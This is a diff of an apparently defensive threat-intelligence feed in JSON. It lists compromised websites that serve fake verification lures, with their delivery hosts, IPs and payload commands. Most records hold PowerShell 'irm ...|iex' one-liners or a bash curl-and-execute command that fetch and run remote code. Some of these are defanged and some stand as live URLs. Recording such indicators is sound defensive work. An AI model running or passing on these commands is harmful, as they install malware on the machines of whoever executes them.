@@ -1,5 +1,110 @@
 [
   {
+    "UrlDomain": "www.binethgallery.com",
+    "DeliveryUrl": [
+      "umttlsche01.cc"
+    ],
+    "PayloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=c3ca"
+    ],
+    "IP": [
+      "185.56.72.228"
+    ],
+    "Related": [
+      {
+        "Value": "https://umttlsche01.cc/cdn/sync/traffic?r=c3ca|iex",
+        "Type": "payload download"
+      },
+      {
+        "Value": "https://umttlsche01.cc/assets/vendor.min.js",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=c3ca|iex",
+    "ResolvedDownloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=c3ca|iex"
+    ],
+    "ReportId": "cmxght2e506i70oml07ht29kw",
+    "ScannedAt": "2026-12-09T18:59:55.373000+00:00"
+  },
+  {
+    "UrlDomain": "christophebroquere.com",
+    "DeliveryUrl": [
+      "tyqkr10q.hurricanewoodwork.com"
+    ],
+    "PayloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "IP": [
+      "195.114.26.170"
+    ],
+    "Related": [],
+    "Payload": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'tyqkr10q[.]hurricanewoodwork[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxghsttp06h60omljff3nhfl",
+    "ScannedAt": "2026-12-09T18:59:44.274000+00:00"
+  },
+  {
+    "UrlDomain": "srbmultitech.com",
+    "DeliveryUrl": [
+      "reptllsch01.cc"
+    ],
+    "PayloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=abdd"
+    ],
+    "IP": [
+      "98.129.229.66"
+    ],
+    "Related": [
+      {
+        "Value": "https://reptllsch01.cc/cdn/sync/traffic?r=abdd|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=abdd|iex",
+    "ResolvedDownloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=abdd|iex"
+    ],
+    "ReportId": "cmxghn11q06cc0omli5qdcsx2",
+    "ScannedAt": "2026-12-09T18:55:13.711000+00:00"
+  },
+  {
+    "UrlDomain": "www.harvest.today",
+    "DeliveryUrl": [
+      "reptllsch01.cc"
+    ],
+    "PayloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=1270",
+      "https://www.harvest.today/",
+      "https://www.harvest.today/wp-content/uploads/2024/05/Harvest-Today-Harvest-Wall-with-plants.jpg",
+      "https://www.harvest.today/wp-content/uploads/2024/03/variety-of-greens-growing-from-the-Harvest-Wall.jpg",
+      "https://www.harvest.today/wp-content/uploads/2022/02/purple-asset.png",
+      "https://www.harvest.today/wp-content/uploads/2022/02/chartreuce-asset.png",
+      "https://www.harvest.today/wp-content/uploads/2022/03/empty-wall-ports-with-tatsoi-plant-growing-on-a-peat-cup.png",
+      "https://www.harvest.today/wp-content/uploads/2022/03/back-of-the-Harvest-Wall-and-a-mint-growing-on-a-peat-cup.png",
+      "https://www.harvest.today/wp-content/uploads/2022/03/Harvest-Wall-port-with-germinating-plants-and-a-basil-on-a-peat-cup.png",
+      "https://www.harvest.today/wp-content/uploads/2022/06/Harvest-Wall-produce.jpg",
+      "https://www.harvest.today/wp-content/uploads/2022/02/little-basil-growing-on-a-single-slot-of-the-Harvest-Wall.png",
+      "https://www.harvest.today/wp-content/uploads/2024/03/Harvest-Wall-panel-wall.jpg",
+      "https://www.harvest.today/wp-content/uploads/2022/01/basil-and-lettuce-on-harvest-wall.jpg"
+    ],
+    "IP": [
+      "141.193.213.10"
+    ],
+    "Related": [
+      {
+        "Value": "https://reptllsch01.cc/cdn/sync/traffic?r=1270|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=1270|iex",
+    "ResolvedDownloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=1270|iex"
+    ],
+    "ReportId": "cmxghg2ov069h0oml008gxq42",
+    "ScannedAt": "2026-12-09T18:49:49.196000+00:00"
+  },
+  {
     "UrlDomain": "www.jetclass.pt",
     "DeliveryUrl": [],
     "PayloadUrl": [
@@ -11866,85 +11971,5 @@
     ],
     "ReportId": "cmx27jz5x06kr0oml1a5tfjza",
     "ScannedAt": "2026-11-29T19:04:08.712000+00:00"
-  },
-  {
-    "UrlDomain": "airlex.es",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "217.160.0.145"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b"
-    ],
-    "ReportId": "cmx270zeh05ys0omlc6d43o6j",
-    "ScannedAt": "2026-11-29T18:49:22.527000+00:00"
-  },
-  {
-    "UrlDomain": "shoppingdaceramica.com.br",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "191.6.211.72"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b"
-    ],
-    "ReportId": "cmx26zv4z05ww0omlndva7vub",
-    "ScannedAt": "2026-11-29T18:48:30.359000+00:00"
-  },
-  {
-    "UrlDomain": "malak-international.co.uk",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "139.59.168.247"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b"
-    ],
-    "ReportId": "cmx26ubh405pt0oml09bz632w",
-    "ScannedAt": "2026-11-29T18:44:11.609000+00:00"
-  },
-  {
-    "UrlDomain": "dev.uniformsbyplanett.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "192.185.48.171"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b"
-    ],
-    "ReportId": "cmx26hcgn05dl0omltj3w1855",
-    "ScannedAt": "2026-11-29T18:34:06.357000+00:00"
   }
 ]
